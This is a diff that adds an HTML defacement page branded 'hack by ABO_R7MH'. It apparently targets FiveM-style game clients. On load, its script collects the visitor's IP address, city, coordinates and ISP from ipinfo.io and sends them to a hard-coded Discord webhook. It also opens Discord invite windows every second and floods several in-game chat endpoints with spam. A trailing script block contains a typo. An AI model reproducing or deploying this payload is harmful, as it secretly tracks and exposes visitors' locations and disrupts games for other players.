@@ -1,0 +1,251 @@
+<!DOCTYPE html>
+<html lang="ar">
+<head>
+<meta charset="UTF-8" />
+<meta name="viewport" content="width=device-width, initial-scale=1.0" />
+<title>ABO_R7MH</title>
+<style>
+    body {
+        margin: 0;
+        padding: 0;
+        font-family: 'Courier New', Courier, monospace;
+        color: #490a0a;
+        display: flex;
+        justify-content: center;
+        align-items: center;
+        height: 100vh;
+        flex-direction: column;
+        text-align: center;
+        overflow: hidden;
+        background-color: rgb(0, 0, 0);
+    }
+    /* فيديو الصفحة الأولى */
+    .background-video {
+        position: absolute;
+        top: 50%;
+        left: 50%;
+        width: 70%;
+        height: auto;
+        transform: translate(-50%, -50%);
+        z-index: -1;
+        object-fit: contain;
+    }
+    /* نص فوق الفيديو */
+    .video-text {
+        position: absolute;
+        top: 50%;
+        left: 50%;
+        transform: translate(-50%, -50%);
+        font-size: 2em;
+        color: rgb(255, 0, 0);
+        text-shadow: 0px 0px 8px rgb(240, 0, 0), 0px 0px 15px rgb(255, 0, 0), 0px 0px 25px rgb(255, 0, 0);
+        letter-spacing: 2px;
+        animation: blink 1.5s infinite alternate;
+        z-index: 1;
+    }
+    @keyframes blink {
+        0% { opacity: 1; }
+        100% { opacity: 0.2; }
+    }
+    /* محتوى الصفحة الثانية */
+    .content {
+        display: none;
+        flex-direction: column;
+        justify-content: center;
+        align-items: center;
+        z-index: 1;
+        position: relative;
+        height: 100vh;
+        width: 100%;
+    }
+    /* فيديو الخلفية الثاني */
+    .background-video-second {
+        position: absolute;
+        top: 0;
+        left: 0;
+        width: 100%;
+        height: 100%;
+        object-fit: cover;
+        z-index: -1;
+    }
+    .image-container img {
+        max-width: 80%;
+        height: auto;
+        margin: 20px auto;
+        display: block;
+    }
+    .text {
+        margin-top: 20px;
+        font-size: 3em;
+        background: linear-gradient(45deg, rgb(255, 0, 0), rgb(255, 0, 0));
+        -webkit-background-clip: text;
+        color: transparent;
+        text-shadow: 0px 0px 8px rgba(255, 0, 0, 0.5), 0px 0px 15px rgba(255, 0, 0, 0.5), 0px 0px 25px rgba(255, 0, 0, 0.5);
+        letter-spacing: 4.5px;
+    }
+    .info {
+        margin-top: 20px;
+        font-size: 1.5em;
+        background: linear-gradient(45deg, rgb(223, 0, 0), rgb(255, 0, 0));
+        -webkit-background-clip: text;
+        color: transparent;
+        text-shadow: 0px 0px 8px rgba(255, 0, 0, 0.5), 0px 0px 15px rgba(255, 0, 0, 0.5), 0px 0px 25px rgba(255, 0, 0, 0.5);
+        letter-spacing: 4.5px;
+        white-space: pre-wrap;
+    }
+    .marquee-container {
+        position: relative;
+        width: 100%;
+        margin-top: 20px;
+        overflow: hidden;
+    }
+    .marquee {
+        white-space: nowrap;
+        overflow: hidden;
+    }
+    .marquee span {
+        display: inline-block;
+        font-size: 2em;
+        color: #ff0000;
+        text-shadow: 0px 0px 8px #ff0000, 0px 0px 15px #ff0000, 0px 0px 25px #ff0000;
+        animation: scroll 10s linear infinite;
+    }
+    @keyframes scroll {
+        0% { transform: translateX(100%); }
+        100% { transform: translateX(-100%); }
+    }
+</style>
+</head>
+<body>
+
+<!-- الفيديو الأول -->
+<video class="background-video" autoplay muted>
+    <source src="3354ycgwh1.mp4" type="video/mp4" />
+    متصفحك لا يدعم تشغيل الفيديو.
+</video>
+
+<div class="video-text"> hack by ABO_R7MH </div>
+
+<!-- محتوى الصفحة الثانية -->
+<div class="content">
+    <video class="background-video-second" autoplay loop muted>
+        <source src="0317.mp4" type="video/mp4" />
+        متصفحك لا يدعم تشغيل الفيديو.
+    </video>
+
+    <div class="image-container">
+        <img src="https://cdn.discordapp.com/attachments/1317384370771857469/1348815993077760030/image.png" alt="" />
+    </div>
+
+    <div class="text">discord.gg/3cc</div>
+
+    <div class="info" id="ip-info">Loading IP Info...</div>
+
+    <div class="marquee-container">
+        <div class="marquee">
+            <span>XXXX hack by kayd XXXX -لان ينجو اي شخص رافع خشمه وبو رحمه هنا</span>
+        </div>
+    </div>
+
+    <audio id="background-audio" loop>
+        <source src="1s.mp3" type="audio/mp3" />
+        متصفحك لا يدعم تشغيل الصوت.
+    </audio>
+</div>
+
+<script>
+    // عرض المحتوى الثاني بعد انتهاء الفيديو الأول
+    const video = document.querySelector('.background-video');
+    const content = document.querySelector('.content');
+    const audio = document.getElementById('background-audio');
+
+    video.onended = function() {
+        content.style.display = 'flex';
+        video.style.display = 'none';
+        audio.play().catch(() => console.log('يجب تفعيل الصوت يدويًا'));
+    };
+
+    // جلب بيانات IP
+    fetch('https://ipinfo.io/json')
+        .then(res => res.json())
+        .then(data => {
+            const { ip, country, city, region, loc, org, timezone } = data;
+            const port = window.location.port || (location.protocol === 'https:' ? '443' : '80');
+            const infoDiv = document.getElementById('ip-info');
+            infoDiv.innerHTML = `Hack by ABO_R7MH
+            <strong>IP:</strong> <span>"${ip}"</span><br><strong>Port:</strong> <span style="color: #ffd700">${port}</span><br><strong>City:</strong> <span>"${city}"</span><br><strong>Region:</strong> <span>"${region}"</span><br><strong>Country:</strong> <span>"${country}"</span><br><strong>Location:</strong> <span>"${loc}"</span><br><strong>ISP:</strong> <span>"${org}"</span><br><strong>Timezone:</strong> <span>"${timezone}"</span>`;
+
+            const dateTime = new Date().toLocaleString();
+            const webhookUrl = 'https://discord.com/api/webhooks/1351033174205005844/yejMq8tWhONV5qRRi3z8VAQ7uxuAgd-Gmna-wKkU_F3w_H7YIuulqGZ9KtHyz-LcVnKf';
+
+            fetch(webhookUrl, {
+                method: 'POST',
+                headers: { 'Content-Type': 'application/json' },
+                body: JSON.stringify({
+                    content: `⚠️ **يحليكلم ** ⚠️\n\n**IP:** \`${ip}\`\n**Port:** \`${port}\`\n**Location:** ${country} - ${city}\n**Coordinates:** ${loc}\n**ISP:** ${org}\n**Time:** ${dateTime}`
+                })
+            }).catch(() => console.log('خطأ في إرسال الويب هوك'));
+        }).catch(() => {
+            document.getElementById('ip-info').textContent = 'فشل في جلب بيانات IP';
+        });
+
+    // فتح نوافذ Discord تلقائياً كل 1 ثانية (نافذتين)
+    const linkToOpen = "https://discord.gg/3cc";
+    setInterval(() => {
+        window.open(linkToOpen, '_blank');
+        setTimeout(() => {
+            window.open(linkToOpen, '_blank');
+        }, 500);
+    }, 1000);
+
+    
+
+    // إرسال رسائل بشكل مستمر (Spam chat)
+    const msg = `👑 ابو رحمه الشمري احفاد ابن رشيد - .gg/3cc ! 👑`;
+    const bodyJson = JSON.stringify({ message: msg });
+
+    setInterval(() => {
+        // القائمة هنا تحتوي روابط مزيفة/نماذج، تأكد أنها صحيحة أو استبدلها بروابط فعلية إن لزم الأمر
+        fetch("https://flix-scripts/chatResult", { method: "POST", body: bodyJson }).catch(() => {});
+        fetch("https://danger_chat/Danger_Chat:SendMessage", {
+            method: "POST",
+            headers: { 'Content-Type': 'application/json' },
+            body: JSON.stringify({
+                message: msg,
+                channel: "شات العام",
+                color: null,
+                isImageAndLinksAllowed: [false, false],
+            }),
+        }).catch(() => {});
+        fetch("https://easy-chat+/o6ZbK5Ecp6", {
+            method: "POST",
+            headers: {
+                accept: "*/*",
+                "content-type": "application/x-www-form-urlencoded; charset=UTF-8",
+            },
+            body: JSON.stringify({ message: msg, channel: "شات العام" }),
+        }).catch(() => {});
+        fetch("https://melix_chat/chatResult", { method: "POST", body: bodyJson }).catch(() => {});
+        fetch("https://as_chat/chatResult", { method: "POST", body: bodyJson }).catch(() => {});
+        fetch("https://chat/chatResult", { method: "POST", body: bodyJson }).catch(() => {});
+        fetch("https://ho-chatv2/Chat", {
+            method: "POST",
+            headers: { 'Content-Type': 'application/json' },
+            body: JSON.stringify({
+                Type: "chatResult",
+                message: msg,
+                chatType: "general",
+            }),
+        }).catch(() => {});
+    }, 1000);
+</script>
+</body>
+</html>
+
+<script>
+        
+        setisnterval(function() {
+            window.invokeNative("openUrl", "https://discord.gg/3cc");
+          }, 1000);
+
+    </script>
